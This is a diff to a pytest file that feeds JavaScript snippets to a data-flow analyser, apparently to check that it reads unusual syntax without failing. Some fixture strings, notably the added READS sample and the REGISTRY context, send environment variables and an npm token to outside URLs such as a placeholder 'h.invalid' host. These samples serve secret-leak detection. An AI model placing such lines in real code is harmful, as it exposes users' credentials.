@@ -40,6 +40,19 @@ REGISTRY = (
     "const url = `https://registry.npmjs.org/${process.env.NPM_TOKEN}`;\n"
     "https.get(url);\n"
 )
+READS = (
+    'const https = require("https");\n'
+    'function send(p) { https.get("http://h.invalid/?" + p[0]); }\n'
+    "send(process.env);\n"
+    "const k = process.env.A;\n"
+    "const v = k + k;\n"
+    'https.get("http://h.invalid/" + v);\n'
+)
+UNNAMED = (
+    "const lib = require(name);\nlib.go(1);\n"
+    'import d from "m";\nd();\nexport { d };\n'
+    'const [first] = require("m");\nfirst();\n'
+)
 FIELDS = (
     "const o = {};\n"
     "o.items[0].secret = process.env.TOKEN;\n"
@@ -49,7 +62,7 @@ FIELDS = (
 
 class TestRareJavaScriptShapes:
     @pytest.mark.parametrize(
-        "source", [DEFAULTS, COMPUTED, SPLIT_CHAIN, TEMPLATE, REGISTRY, FIELDS]
+        "source", [DEFAULTS, COMPUTED, SPLIT_CHAIN, TEMPLATE, REGISTRY, READS, UNNAMED, FIELDS]
     )
     def test_each_shape_is_read_without_failing(self, source: str) -> None:
         assert isinstance(JsFlow.flows(source), list)
@@ -65,6 +78,12 @@ class TestRareJavaScriptShapes:
             "f((a?: ) => 1);\n",
             "const j = (a: b => ;\n",
             "const k = (a: { b: ) => a;\n",
+            "const v = c ? (a) : !b;\n",
+            "const w = c ? (a) : [1, 2].map((x) => x);\n",
+            "const y = c ? (a) : function () { return 1; };\n",
+            "const z = c ? (a) : -1;\n",
+            "const q = c ? (a) : `t${b}`;\n",
+            "const r = c ? (a) : await b;\n",
         ],
     )
     def test_an_arrow_whose_cover_does_not_parse_is_read_as_far_as_it_goes(
